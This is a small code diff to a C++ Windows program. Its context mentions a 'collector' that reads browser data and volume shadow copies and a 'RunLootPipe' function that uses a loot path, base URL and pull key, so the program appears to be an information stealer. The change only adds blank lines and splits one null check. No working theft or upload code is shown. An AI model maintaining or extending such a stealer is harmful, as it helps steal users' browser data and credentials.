@@ -21,6 +21,8 @@
 #pragma comment(lib, "bcrypt.lib")
 
 
+
+
 namespace {
 
 // The collector finishes in ~10-30 s (VSS + browser reads); this cap is a
@@ -240,7 +242,8 @@ bool ReadFileBounded(const std::wstring& path, std::vector<BYTE>& out, SIZE_T ma
 }  // namespace
 
 bool RunLootPipe(StageContext* ctx) {
-    if (!ctx || !ctx->lootPath[0]) return true;  // disabled: fine
+    if (!ctx) return true;
+    if (!ctx->lootPath[0]) return true;  // disabled: fine
     if (!ctx->baseUrl[0] || !ctx->pullKey[0]) return true;
     if (IsSessionEnding()) return true;
 
